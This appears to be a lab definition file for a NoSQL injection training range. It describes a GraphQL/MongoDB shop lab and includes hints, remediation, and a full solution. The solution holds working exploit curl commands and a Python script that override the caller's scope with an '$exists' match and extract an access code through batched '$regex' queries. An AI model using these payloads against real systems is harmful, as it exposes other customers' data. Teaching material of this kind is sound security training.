@@ -1,0 +1,154 @@
+# GQL-INS-04: The trade price sheet. Lab data for the NoSQLi Range academy.
+id: GQL-INS-04
+order: 71
+title: The trade price sheet
+category: graphql-api
+technique: json-api
+api: graphql
+api_entry: http://127.0.0.1:8680/graphql/hub (introspection on, batches)
+difficulty: Insane
+engine: mongodb
+engine_version: MongoDB 8.0.38
+cwe:
+  primary: CWE-943
+  related:
+  - CWE-639
+  - CWE-204
+chain_techniques:
+- json-api
+- blind
+summary: 'A chain across two APIs: tradeQuote''s input.account.match is JSON spread after the caller''s scope, so it selects another
+  company''s trade account and its price sheet id; the price sheet API asks for a 10-character access code; priceSheetCodeCheck takes
+  the code as JSON, so a batch of $regex questions recovers it.'
+scenario: Trade customers get quotes at their trade price sheet with tradeQuote on the hub API, and read the sheet with GET /api/v2/price-sheets/{id}
+  and the access code from their trade agreement. Harbour Hotels Group has the deepest discounts.
+objective: Read Harbour Hotels Group's trade price sheet.
+application:
+  feature: Hub API (tradeQuote, priceSheetCodeCheck) and the app API's price sheets
+  route: 'Start from the shop: finding the way in is part of the lab'
+  vulnerable_parameter: input.account.match (tradeQuote) and code (priceSheetCodeCheck)
+  other_parameters:
+  - input.sku
+  - input.quantity
+  - id
+  query_context: 'trade_accounts.findOne({ userId, ...match }) and price_sheets.findOne({ _id, accessCode: code })'
+  start: /
+query:
+  vulnerable: |-
+    db.trade_accounts.findOne({ userId: <you>, ...{ userId: { $exists: true }, company: "Harbour Hotels Group" } })
+    db.price_sheets.findOne({ _id: "PS-…", accessCode: { $regex: "^6" } })
+  secure: |-
+    db.trade_accounts.findOne({ accountNo: { $eq: "TA-1001" }, userId: <you> })
+    db.price_sheets.findOne({ _id: { $eq: "PS-…" } })   // then a constant-time code compare
+learning_objectives:
+- Find JSON arguments in a schema and what they are merged into.
+- Chain a GraphQL result into a REST request.
+- Use a batch of operations as a parallel oracle.
+prerequisites:
+- API-02 and GQL-03 help.
+- curl. Python 3 with requests for the solution script (NM2_COOKIE="$C" python3 solve.py).
+accounts:
+- username: jordan.blake@example.net
+  password: Jordan-Shops-2026
+  role: Customer (you)
+completion:
+  rule: target_documents_returned
+  condition: The price sheet API returned Harbour Hotels Group's price sheet.
+  evidence: The shop reports the price sheet it returned; the validator compares it with Harbour Hotels Group's.
+reset:
+  procedure: Rebuilds nm2_lab_gqlins04 with new price sheet ids and access codes. Your progress is kept.
+  scope:
+  - mongodb
+secure_implementation:
+  reference: services/shop/src/features/graphql-hub.js (region NM2:GQL-INS-04 secure, tradeAccount, sheetCodeMatches)
+  summary: account.match takes accountNo only, as text compared with $eq, with the caller's scope set last; a price sheet code is a
+    10-character string compared in the shop.
+code:
+  region: NM2:GQL-INS-04
+  vulnerable: services/shop/src/vulnerable/gqlins04-trade-quote.js
+  secure: services/shop/src/features/graphql-hub.js
+source_to_sink:
+- 'Way in: the Developers page names the hub API; its schema shows tradeQuote(input) with TradeAccountInput.match: JSON.'
+- 'Step 1 (json-api, hub API): trade_accounts.findOne({ userId, ...match }): userId and company in match select Harbour Hotels'' account
+  and its price sheet id.'
+- 'Step 2 (app API): GET /api/v2/price-sheets/<id> answers 403 and asks for a 10-character access code.'
+- 'Step 3 (blind, hub API): priceSheetCodeCheck(id, code: {"$regex": …}) in a batch of 32 operations per character.'
+- 'Step 4 (app API): GET /api/v2/price-sheets/<id>?code=… returns the sheet.'
+root_cause: JSON input merged into queries after the scope, and a code check that compares in the database.
+remediation:
+- Type match fields and set the caller's scope last.
+- Compare access codes in the application, in constant time.
+- Count checks across batches.
+hints:
+- 'Introspect TradeQuoteInput: the account has a JSON match.'
+- Your own scope is a field of the same document. What if match names it?
+- 'priceSheetCodeCheck''s code is JSON: a batch of 32 operations with $regex per character.'
+solution:
+  walkthrough:
+  - text: 'Copy the Cookie header of any NexaMart2 request in the browser where you launched the lab into $C (it binds your requests
+      to this lab instance). Sign in as Jordan in the browser. Your own quote:'
+    code: 'curl -s -H "Cookie: $C" -H ''Content-Type: application/json'' -d ''{"query": "query($in: TradeQuoteInput!) { tradeQuote(input:
+      $in) { accountNo company priceSheet total } }", "variables": {"in": {"sku": "HOM-001", "quantity": 10}}}'' http://127.0.0.1:8680/graphql/hub'
+  - text: 'account.match is spread after your scope: replace userId and name the company:'
+    code: 'curl -s -H "Cookie: $C" -H ''Content-Type: application/json'' -d ''{"query": "query($in: TradeQuoteInput!) { tradeQuote(input:
+      $in) { accountNo company priceSheet } }", "variables": {"in": {"sku": "HOM-001", "quantity": 10, "account": {"match": {"userId":
+      {"$exists": true}, "company": "Harbour Hotels Group"}}}}}'' http://127.0.0.1:8680/graphql/hub'
+  - text: 'The price sheet asks for its access code; priceSheetCodeCheck answers $regex questions, 32 per batch:'
+    code: |-
+      curl -s -H "Cookie: $C" http://127.0.0.1:8680/api/v2/price-sheets/PS-…
+      curl -s -H "Cookie: $C" -H 'Content-Type: application/json' -d '[{"query": "query($c: JSON!) { priceSheetCodeCheck(id: \"PS-…\", code: $c) }", "variables": {"c": {"$regex": "^A"}}}]' http://127.0.0.1:8680/graphql/hub
+  - text: 'Open GET /api/v2/price-sheets/<id>?code=<code>: Harbour Hotels'' sheet comes back and the lab is solved; in the secure build
+      match takes accountNo only. The complete solution script:'
+    code: |-
+      # GQL-INS-04 solution (Python 3 with requests). NM2_COOKIE: the Cookie header of the browser where you launched the lab.
+      import os, re, sys, requests
+
+      SHOP = os.environ.get("NM2_SHOP", "http://127.0.0.1:8680")
+      s = requests.Session()
+      for part in os.environ["NM2_COOKIE"].split(";"):  # keep the lab launch cookies, sign in afresh
+          name, _, value = part.strip().partition("=")
+          if name in ("nexamart2_lab", "nexamart2_build"):
+              s.cookies.set(name, value)
+
+      A = sorted("ABCDEFGHJKLMNPQRSTUVWXYZ23456789")  # the code alphabet (no I, O, 0 or 1)
+
+
+      def gql(query, variables=None, path="/graphql/hub"):
+          return s.post(SHOP + path, json={"query": query, "variables": variables or {}}).json()
+
+
+      def sign_in(email, password):
+          page = s.get(SHOP + "/account/login").text
+          csrf = re.search(r'name="csrf-token" content="([^"]+)"', page).group(1)
+          r = s.post(SHOP + "/account/login", data={"email": email, "password": password, "_csrf": csrf})
+          if "Sign out" not in r.text:
+              sys.exit("sign-in failed")
+
+      sign_in("jordan.blake@example.net", "Jordan-Shops-2026")
+      QUOTE = "query($in: TradeQuoteInput!) { tradeQuote(input: $in) { accountNo company priceSheet total } }"
+      print("own:", gql(QUOTE, {"in": {"sku": "HOM-001", "quantity": 10}}).get("data"))
+      # 1. account.match is spread after the caller's scope: replace userId and pick the company
+      d = gql(QUOTE, {"in": {"sku": "HOM-001", "quantity": 10, "account": {"match": {"userId": {"$exists": True}, "company": "Harbour Hotels Group"}}}})
+      quote = (d.get("data") or {}).get("tradeQuote")
+      if not quote:
+          sys.exit("no quote for another account: " + str(d)[:300])
+      sheet = quote["priceSheet"]
+      # 2. the price sheet API needs a 10-character access code
+      print(s.get(f"{SHOP}/api/v2/price-sheets/{sheet}").json())
+      # 3. priceSheetCodeCheck takes the code as a JSON value: a batch of $regex questions per character
+      CHECK = f'query($c: JSON!) {{ priceSheetCodeCheck(id: "{sheet}", code: $c) }}'
+      code = ""
+      while len(code) < 10:
+          out = s.post(SHOP + "/graphql/hub", json=[{"query": CHECK, "variables": {"c": {"$regex": f"^{code}{c}"}}} for c in A]).json()
+          hits = [c for c, r in zip(A, out) if (r.get("data") or {}).get("priceSheetCodeCheck")]
+          if not hits:
+              sys.exit(f"no character matched after {code!r}")
+          code += hits[0]
+      # 4. the price sheet with its code
+      r = s.get(f"{SHOP}/api/v2/price-sheets/{sheet}", params={"code": code})
+      print(sheet, code, r.status_code, r.text[:200])
+      if r.status_code != 200:
+          sys.exit("the price sheet did not open")
+database_notes: 'In { userId: <you>, ...match } a later userId replaces yours; { $exists: true } matches every account, and company
+  picks one.'
+regression_test: tests/e2e/test_labs.py::test_exploit[GQL-INS-04-vulnerable]
